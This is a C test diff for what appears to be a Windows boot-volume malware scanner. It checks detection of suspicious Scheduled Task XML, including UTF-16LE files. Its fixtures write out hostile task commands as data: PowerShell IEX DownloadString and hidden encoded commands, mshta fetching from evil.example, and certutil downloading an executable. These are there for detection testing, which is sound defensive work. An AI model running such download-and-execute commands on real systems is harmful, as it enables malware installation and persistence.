@@ -786,6 +786,93 @@ static void test_catalog(void) {
     TEST_PASS("test_catalog");
 }
 
+/* Task Scheduler XML in UTF-16LE, as Windows writes it: BOM (optional), then every ASCII char followed by a NUL. */
+static size_t utf16le(const char *s, bool bom, uint8_t *out, size_t cap) {
+    size_t n = 0;
+    if (bom && cap >= 2) {
+        out[n++] = 0xFF;
+        out[n++] = 0xFE;
+    }
+    for (; *s && n + 2 <= cap; s++) {
+        out[n++] = (uint8_t)*s;
+        out[n++] = 0;
+    }
+    return n;
+}
+
+static const char *task_xml(const char *cmd, const char *args, char *out, size_t n) {
+    snprintf(out, n,
+             "<?xml version=\"1.0\" encoding=\"UTF-16\"?>\n<Task version=\"1.2\" "
+             "xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\n  <Actions Context=\"Author\">\n"
+             "    <Exec>\n      <Command>%s</Command>\n%s%s%s    </Exec>\n  </Actions>\n</Task>\n",
+             cmd, args ? "      <Arguments>" : "", args ? args : "", args ? "</Arguments>\n" : "");
+    return out;
+}
+
+static void test_sched_tasks(void) {
+    TEST_START("test_sched_tasks");
+    static const struct { const char *cmd, *args; bool bad; } cases[] = {
+        { "%windir%\\system32\\defrag.exe", "-c -h -o -$", false },
+        { "C:\\Windows\\System32\\sc.exe", "start wuauserv", false },
+        { "%systemroot%\\system32\\usoclient.exe", "StartScan", false },
+        { "C:\\Program Files\\Google\\Update\\GoogleUpdate.exe", "/ua /installsource scheduler", false },
+        { "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.24090.11-0\\MpCmdRun.exe",
+          "Scan -ScheduleJob -ScanTrigger 55", false },
+        { "%localappdata%\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe", "/reporting", false },
+        { "powershell.exe", "-NoProfile -ExecutionPolicy Bypass -File \"C:\\Program Files\\Vendor\\job.ps1\"", false },
+        { "powershell.exe", "-NoP -W Hidden -EncodedCommand SQBFAFgA", true },
+        { "powershell", "-c \"IEX (New-Object Net.WebClient).DownloadString('http://x/a')\"", true },
+        { "mshta.exe", "https://evil.example/p.hta", true },
+        { "C:\\Windows\\System32\\certutil.exe", "-urlcache -f http://x/a.exe C:\\Users\\Public\\a.exe", true },
+        { "rundll32.exe", "C:\\ProgramData\\x\\y.dll,Start", true },
+        { "C:\\Users\\bob\\AppData\\Roaming\\svc\\svc.exe", NULL, true },
+        { "C:\\Windows\\Temp\\upd.exe", NULL, true },
+    };
+    char xml[1024], cmd[256];
+    uint8_t wide[2048];
+    for (size_t i = 0; i < sizeof(cases) / sizeof(cases[0]); i++) {
+        task_xml(cases[i].cmd, cases[i].args, xml, sizeof(xml));
+        ASSERT_TRUE((winboot_inspect_task_xml((const uint8_t *)xml, strlen(xml), cmd, sizeof(cmd)) != NULL) == cases[i].bad,
+                    cases[i].cmd);
+        for (int bom = 0; bom < 2; bom++) {
+            size_t n = utf16le(xml, bom == 1, wide, sizeof(wide));
+            ASSERT_TRUE((winboot_inspect_task_xml(wide, n, cmd, sizeof(cmd)) != NULL) == cases[i].bad, cases[i].cmd);
+        }
+    }
+    task_xml("mshta.exe", "https://evil.example/p.hta", xml, sizeof(xml));
+    ASSERT_TRUE(winboot_inspect_task_xml((const uint8_t *)xml, strlen(xml), cmd, sizeof(cmd)) != NULL, "mshta");
+    ASSERT_TRUE(strstr(cmd, "mshta.exe https://evil.example") != NULL, "cmdline holds Command and Arguments");
+    const char *upper = "<TASK><ACTIONS><EXEC><COMMAND>C:\\Users\\Public\\x.exe</COMMAND></EXEC></ACTIONS></TASK>";
+    ASSERT_TRUE(winboot_inspect_task_xml((const uint8_t *)upper, strlen(upper), NULL, 0) != NULL, "tags match any case");
+    const char *outside = "<Task><Command>C:\\Users\\Public\\x.exe</Command><Exec></Exec></Task>";
+    ASSERT_TRUE(winboot_inspect_task_xml((const uint8_t *)outside, strlen(outside), NULL, 0) == NULL,
+                "a Command outside <Exec> is no action");
+
+    /* End to end: System32/Tasks walked case-insensitively, a benign Microsoft task and a UTF-16LE dropper. */
+    mk("WINDOWS/system32/Tasks");
+    mk("WINDOWS/system32/Tasks/Microsoft");
+    mk("WINDOWS/system32/Tasks/Microsoft/Windows");
+    mk("WINDOWS/system32/Tasks/Microsoft/Windows/Defrag");
+    task_xml("%windir%\\system32\\defrag.exe", "-c -h -o -$", xml, sizeof(xml));
+    put("WINDOWS/system32/Tasks/Microsoft/Windows/Defrag/ScheduledDefrag", wide, utf16le(xml, true, wide, sizeof(wide)));
+    task_xml("powershell.exe", "-w hidden -enc SQBFAFgA", xml, sizeof(xml));
+    put("WINDOWS/system32/Tasks/OneDrive Updater", wide, utf16le(xml, true, wide, sizeof(wide)));
+    winboot_scan_result_t *r = calloc(1, sizeof(*r));
+    ASSERT_TRUE(r != NULL, "alloc");
+    ASSERT_INT_EQ(winboot_scan_rootfs(g_root, r), BOOTLE_OK, "Scan runs");
+    ASSERT_TRUE(has_finding(r, "OneDrive Updater", ""), "UTF-16LE dropper task reported");
+    ASSERT_TRUE(!has_finding(r, "ScheduledDefrag", ""), "stock defrag task is clean");
+    int high = 0;
+    for (int i = 0; i < r->threats_detected; i++)
+        high += strcmp(r->findings[i].rule_id, "WIN_SCHED_TASK_SUSPICIOUS") == 0 && r->findings[i].severity == SEVERITY_HIGH;
+    ASSERT_INT_EQ(high, 1, "one HIGH task finding");
+    free(r);
+    char rm[600];
+    snprintf(rm, sizeof(rm), "rm -rf '%s/WINDOWS/system32/Tasks'", g_root);
+    ASSERT_TRUE(system(rm) == 0, "cleanup");
+    TEST_PASS("test_sched_tasks");
+}
+
 int main(void) {
     printf("\n--- Running Windows Boot Engine Tests ---\n");
     if (!mkdtemp(g_root)) {
@@ -809,6 +896,7 @@ int main(void) {
     test_no_drivers_dir();
     test_ransomware();
     test_catalog();
+    test_sched_tasks();
     char cmd[128];
     snprintf(cmd, sizeof(cmd), "rm -rf '%s'", g_root);
     if (system(cmd) != 0) fprintf(stderr, "warning: cleanup of %s failed\n", g_root);
